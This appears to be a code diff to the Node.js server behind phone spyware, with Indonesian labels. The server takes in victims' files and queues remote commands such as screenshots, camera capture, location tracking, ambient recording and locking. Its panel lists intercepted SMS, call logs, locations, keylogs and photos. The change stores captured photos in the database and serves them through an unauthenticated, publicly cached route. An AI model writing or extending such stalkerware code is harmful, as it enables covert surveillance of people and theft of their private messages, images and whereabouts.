@@ -2,8 +2,6 @@ const express = require('express');
 const { Pool } = require('pg');
 const multer = require('multer');
 const crypto = require('crypto');
-const path = require('path');
-const fs = require('fs');
 
 const app = express();
 const pool = new Pool({
@@ -11,13 +9,12 @@ const pool = new Pool({
   ssl: { rejectUnauthorized: false }
 });
 const ADMIN = process.env.ADMIN_KEY || 'ganti-kunci-ini';
-const UP = path.join(__dirname, 'uploads');
-fs.mkdirSync(UP, { recursive: true });
-const upload = multer({ dest: UP, limits: { fileSize: 20 * 1024 * 1024 } });
+const upload = multer({
+  storage: multer.memoryStorage(),
+  limits: { fileSize: 15 * 1024 * 1024 }
+});
 
 app.use(express.json({ limit: '2mb' }));
-app.use('/files', express.static(UP));
-
 const q = (t, p) => pool.query(t, p);
 
 async function devAuth(req, res, next) {
@@ -88,8 +85,8 @@ app.post('/v1/ingest/heartbeat', devAuth, async (req, res) => {
 
 app.post('/v1/ingest/file', devAuth, upload.single('file'), async (req, res) => {
   if (!req.file) return res.status(400).json({ ok: false });
-  await q('INSERT INTO files (device,kind,name) VALUES ($1,$2,$3)',
-    [req.dev, req.body.kind || 'file', req.file.filename]);
+  await q('INSERT INTO files (device,kind,name,mime,data) VALUES ($1,$2,$3,$4,$5)',
+    [req.dev, req.body.kind || 'file', req.file.originalname, req.file.mimetype, req.file.buffer]);
   res.json({ ok: true });
 });
 
@@ -100,6 +97,14 @@ app.get('/v1/commands', devAuth, async (req, res) => {
   const r = await q('SELECT id, code FROM commands WHERE device=$1 AND sent_at IS NULL ORDER BY id LIMIT 10', [req.dev]);
   for (const row of r.rows) await q('UPDATE commands SET sent_at=now() WHERE id=$1', [row.id]);
   res.json({ commands: r.rows.map(x => ({ code: x.code })) });
+});
+
+app.get('/files/:id', async (req, res) => {
+  const r = await q('SELECT mime, data FROM files WHERE id=$1', [req.params.id]);
+  if (!r.rowCount) return res.status(404).end();
+  res.set('Content-Type', r.rows[0].mime || 'application/octet-stream');
+  res.set('Cache-Control', 'public, max-age=86400');
+  res.send(r.rows[0].data);
 });
 
 app.get('/', (req, res) => res.redirect('/panel?key=' + (req.query.key || '')));
@@ -114,7 +119,7 @@ app.get('/panel', async (req, res) => {
     q('SELECT * FROM calls WHERE device=$1 ORDER BY id DESC LIMIT 40', [d.id]),
     q('SELECT * FROM locations WHERE device=$1 ORDER BY id DESC LIMIT 20', [d.id]),
     q('SELECT * FROM keylogs WHERE device=$1 ORDER BY id DESC LIMIT 40', [d.id]),
-    q('SELECT * FROM files WHERE device=$1 ORDER BY id DESC LIMIT 12', [d.id])
+    q('SELECT id FROM files WHERE device=$1 ORDER BY id DESC LIMIT 12', [d.id])
   ]);
   const esc = s => String(s ?? '').replace(/[<>&]/g, c => ({ '<': '&lt;', '>': '&gt;', '&': '&amp;' }[c]));
   const when = t => new Date(Number(t)).toLocaleString('id-ID');
@@ -131,7 +136,7 @@ ${devs.rows.map(x => `<div class=m>${esc(x.model)} · ${esc(x.device_id)} · bat
 ${['SCREENSHOT', 'CAMERA_FRONT', 'CAMERA_BACK', 'LOCATE', 'AMBIENT_30', 'LOCK']
     .map(c => `<button onclick="cmd('${c}')">${c}</button>`).join('')}
 <h2>Foto & screenshot</h2>
-${files.rows.map(f => `<a href="/files/${f.name}" target=_blank><img src="/files/${f.name}"></a>`).join('') || '<div class=m>belum ada</div>'}
+${files.rows.map(f => `<a href="/files/${f.id}" target=_blank><img src="/files/${f.id}"></a>`).join('') || '<div class=m>belum ada</div>'}
 <h2>SMS</h2><table>${sms.rows.map(s => `<tr><td class=m>${esc(s.address)}<br>${when(s.ts)}</td><td>${esc(s.body)}</td></tr>`).join('')}</table>
 <h2>Panggilan</h2><table>${calls.rows.map(c => `<tr><td class=m>${esc(c.number)}</td><td>${c.type} · ${c.duration}s</td><td class=m>${when(c.ts)}</td></tr>`).join('')}</table>
 <h2>Lokasi</h2><table>${locs.rows.map(l => `<tr><td class=m>${when(l.ts)}</td><td><a href="https://maps.google.com/?q=${l.lat},${l.lng}" target=_blank>${l.lat.toFixed(5)}, ${l.lng.toFixed(5)}</a></td></tr>`).join('')}</table>
